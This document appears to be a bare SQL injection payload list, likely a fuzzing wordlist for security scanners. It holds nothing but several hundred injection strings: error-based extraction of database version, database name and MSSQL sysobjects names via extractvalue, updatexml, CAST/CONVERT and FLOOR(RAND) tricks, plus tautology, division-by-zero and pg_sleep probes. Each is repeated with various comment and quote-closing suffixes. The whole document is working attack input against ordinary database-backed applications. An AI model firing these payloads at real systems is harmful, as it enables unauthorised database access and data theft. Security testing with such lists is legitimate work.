+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))--
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))#
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))/*
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))')--
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))")--
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))'--
+" OR "1"="1" AND exp(~(SELECT * FROM (SELECT version())x))"--
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)--
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)#
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)/*
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)')--
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)")--
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)'--
+" OR "1"="1" AND 1=CAST((SELECT version()) AS INT)"--
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)--
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)#
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)/*
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)')--
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)")--
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)'--
+" OR "1"="1" AND 1=CAST((SELECT database()) AS INT)"--
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)--
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)#
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)/*
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)')--
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)")--
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)'--
+" OR "1"="1" AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)"--
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))--
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))#
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))/*
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))')--
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))")--
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))'--
+" OR "1"="1" AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))"--
+" OR "1"="1" AND 1=pg_sleep(0)::int
+" OR "1"="1" AND 1=pg_sleep(0)::int--
+" OR "1"="1" AND 1=pg_sleep(0)::int#
+" OR "1"="1" AND 1=pg_sleep(0)::int/*
+" OR "1"="1" AND 1=pg_sleep(0)::int')--
+" OR "1"="1" AND 1=pg_sleep(0)::int")--
+" OR "1"="1" AND 1=pg_sleep(0)::int'--
+" OR "1"="1" AND 1=pg_sleep(0)::int"--
+1 AND CAST(1 AS INT)
+1 AND CAST(1 AS INT)--
+1 AND CAST(1 AS INT)#
+1 AND CAST(1 AS INT)/*
+1 AND CAST(1 AS INT)')--
+1 AND CAST(1 AS INT)")--
+1 AND CAST(1 AS INT)'--
+1 AND CAST(1 AS INT)"--
+1 AND CONVERT(INT,1)
+1 AND CONVERT(INT,1)--
+1 AND CONVERT(INT,1)#
+1 AND CONVERT(INT,1)/*
+1 AND CONVERT(INT,1)')--
+1 AND CONVERT(INT,1)")--
+1 AND CONVERT(INT,1)'--
+1 AND CONVERT(INT,1)"--
+1 AND 1/0
+1 AND 1/0--
+1 AND 1/0#
+1 AND 1/0/*
+1 AND 1/0')--
+1 AND 1/0")--
+1 AND 1/0'--
+1 AND 1/0"--
+1 AND 1=(SELECT 1/0)
+1 AND 1=(SELECT 1/0)--
+1 AND 1=(SELECT 1/0)#
+1 AND 1=(SELECT 1/0)/*
+1 AND 1=(SELECT 1/0)')--
+1 AND 1=(SELECT 1/0)")--
+1 AND 1=(SELECT 1/0)'--
+1 AND 1=(SELECT 1/0)"--
+1 AND extractvalue(1,concat(0x3a,version()))
+1 AND extractvalue(1,concat(0x3a,version()))--
+1 AND extractvalue(1,concat(0x3a,version()))#
+1 AND extractvalue(1,concat(0x3a,version()))/*
+1 AND extractvalue(1,concat(0x3a,version()))')--
+1 AND extractvalue(1,concat(0x3a,version()))")--
+1 AND extractvalue(1,concat(0x3a,version()))'--
+1 AND extractvalue(1,concat(0x3a,version()))"--
+1 AND updatexml(1,concat(0x3a,version()),1)
+1 AND updatexml(1,concat(0x3a,version()),1)--
+1 AND updatexml(1,concat(0x3a,version()),1)#
+1 AND updatexml(1,concat(0x3a,version()),1)/*
+1 AND updatexml(1,concat(0x3a,version()),1)')--
+1 AND updatexml(1,concat(0x3a,version()),1)")--
+1 AND updatexml(1,concat(0x3a,version()),1)'--
+1 AND updatexml(1,concat(0x3a,version()),1)"--
+1 AND exp(~(SELECT * FROM (SELECT version())x))
+1 AND exp(~(SELECT * FROM (SELECT version())x))--
+1 AND exp(~(SELECT * FROM (SELECT version())x))#
+1 AND exp(~(SELECT * FROM (SELECT version())x))/*
+1 AND exp(~(SELECT * FROM (SELECT version())x))')--
+1 AND exp(~(SELECT * FROM (SELECT version())x))")--
+1 AND exp(~(SELECT * FROM (SELECT version())x))'--
+1 AND exp(~(SELECT * FROM (SELECT version())x))"--
+1 AND 1=CAST((SELECT version()) AS INT)
+1 AND 1=CAST((SELECT version()) AS INT)--
+1 AND 1=CAST((SELECT version()) AS INT)#
+1 AND 1=CAST((SELECT version()) AS INT)/*
+1 AND 1=CAST((SELECT version()) AS INT)')--
+1 AND 1=CAST((SELECT version()) AS INT)")--
+1 AND 1=CAST((SELECT version()) AS INT)'--
+1 AND 1=CAST((SELECT version()) AS INT)"--
+1 AND 1=CAST((SELECT database()) AS INT)
+1 AND 1=CAST((SELECT database()) AS INT)--
+1 AND 1=CAST((SELECT database()) AS INT)#
+1 AND 1=CAST((SELECT database()) AS INT)/*
+1 AND 1=CAST((SELECT database()) AS INT)')--
+1 AND 1=CAST((SELECT database()) AS INT)")--
+1 AND 1=CAST((SELECT database()) AS INT)'--
+1 AND 1=CAST((SELECT database()) AS INT)"--
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)--
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)#
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)/*
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)')--
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)")--
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)'--
+1 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)"--
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))--
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))#
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))/*
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))')--
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))")--
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))'--
+1 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))"--
+1 AND 1=pg_sleep(0)::int
+1 AND 1=pg_sleep(0)::int--
+1 AND 1=pg_sleep(0)::int#
+1 AND 1=pg_sleep(0)::int/*
+1 AND 1=pg_sleep(0)::int')--
+1 AND 1=pg_sleep(0)::int")--
+1 AND 1=pg_sleep(0)::int'--
+1 AND 1=pg_sleep(0)::int"--
+0 AND CAST(1 AS INT)
+0 AND CAST(1 AS INT)--
+0 AND CAST(1 AS INT)#
+0 AND CAST(1 AS INT)/*
+0 AND CAST(1 AS INT)')--
+0 AND CAST(1 AS INT)")--
+0 AND CAST(1 AS INT)'--
+0 AND CAST(1 AS INT)"--
+0 AND CONVERT(INT,1)
+0 AND CONVERT(INT,1)--
+0 AND CONVERT(INT,1)#
+0 AND CONVERT(INT,1)/*
+0 AND CONVERT(INT,1)')--
+0 AND CONVERT(INT,1)")--
+0 AND CONVERT(INT,1)'--
+0 AND CONVERT(INT,1)"--
+0 AND 1/0
+0 AND 1/0--
+0 AND 1/0#
+0 AND 1/0/*
+0 AND 1/0')--
+0 AND 1/0")--
+0 AND 1/0'--
+0 AND 1/0"--
+0 AND 1=(SELECT 1/0)
+0 AND 1=(SELECT 1/0)--
+0 AND 1=(SELECT 1/0)#
+0 AND 1=(SELECT 1/0)/*
+0 AND 1=(SELECT 1/0)')--
+0 AND 1=(SELECT 1/0)")--
+0 AND 1=(SELECT 1/0)'--
+0 AND 1=(SELECT 1/0)"--
+0 AND extractvalue(1,concat(0x3a,version()))
+0 AND extractvalue(1,concat(0x3a,version()))--
+0 AND extractvalue(1,concat(0x3a,version()))#
+0 AND extractvalue(1,concat(0x3a,version()))/*
+0 AND extractvalue(1,concat(0x3a,version()))')--
+0 AND extractvalue(1,concat(0x3a,version()))")--
+0 AND extractvalue(1,concat(0x3a,version()))'--
+0 AND extractvalue(1,concat(0x3a,version()))"--
+0 AND updatexml(1,concat(0x3a,version()),1)
+0 AND updatexml(1,concat(0x3a,version()),1)--
+0 AND updatexml(1,concat(0x3a,version()),1)#
+0 AND updatexml(1,concat(0x3a,version()),1)/*
+0 AND updatexml(1,concat(0x3a,version()),1)')--
+0 AND updatexml(1,concat(0x3a,version()),1)")--
+0 AND updatexml(1,concat(0x3a,version()),1)'--
+0 AND updatexml(1,concat(0x3a,version()),1)"--
+0 AND exp(~(SELECT * FROM (SELECT version())x))
+0 AND exp(~(SELECT * FROM (SELECT version())x))--
+0 AND exp(~(SELECT * FROM (SELECT version())x))#
+0 AND exp(~(SELECT * FROM (SELECT version())x))/*
+0 AND exp(~(SELECT * FROM (SELECT version())x))')--
+0 AND exp(~(SELECT * FROM (SELECT version())x))")--
+0 AND exp(~(SELECT * FROM (SELECT version())x))'--
+0 AND exp(~(SELECT * FROM (SELECT version())x))"--
+0 AND 1=CAST((SELECT version()) AS INT)
+0 AND 1=CAST((SELECT version()) AS INT)--
+0 AND 1=CAST((SELECT version()) AS INT)#
+0 AND 1=CAST((SELECT version()) AS INT)/*
+0 AND 1=CAST((SELECT version()) AS INT)')--
+0 AND 1=CAST((SELECT version()) AS INT)")--
+0 AND 1=CAST((SELECT version()) AS INT)'--
+0 AND 1=CAST((SELECT version()) AS INT)"--
+0 AND 1=CAST((SELECT database()) AS INT)
+0 AND 1=CAST((SELECT database()) AS INT)--
+0 AND 1=CAST((SELECT database()) AS INT)#
+0 AND 1=CAST((SELECT database()) AS INT)/*
+0 AND 1=CAST((SELECT database()) AS INT)')--
+0 AND 1=CAST((SELECT database()) AS INT)")--
+0 AND 1=CAST((SELECT database()) AS INT)'--
+0 AND 1=CAST((SELECT database()) AS INT)"--
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)--
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)#
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)/*
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)')--
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)")--
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)'--
+0 AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),0x3a,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.TABLES GROUP BY x)y)"--
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))--
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))#
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))/*
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))')--
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))")--
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))'--
+0 AND 1=CONVERT(int,(SELECT TOP 1 name FROM sysobjects))"--
+0 AND 1=pg_sleep(0)::int
+0 AND 1=pg_sleep(0)::int--
+0 AND 1=pg_sleep(0)::int#
+0 AND 1=pg_sleep(0)::int/*
+0 AND 1=pg_sleep(0)::int')--
+0 AND 1=pg_sleep(0)::int")--
+0 AND 1=pg_sleep(0)::int'--
+0 AND 1=pg_sleep(0)::int"--
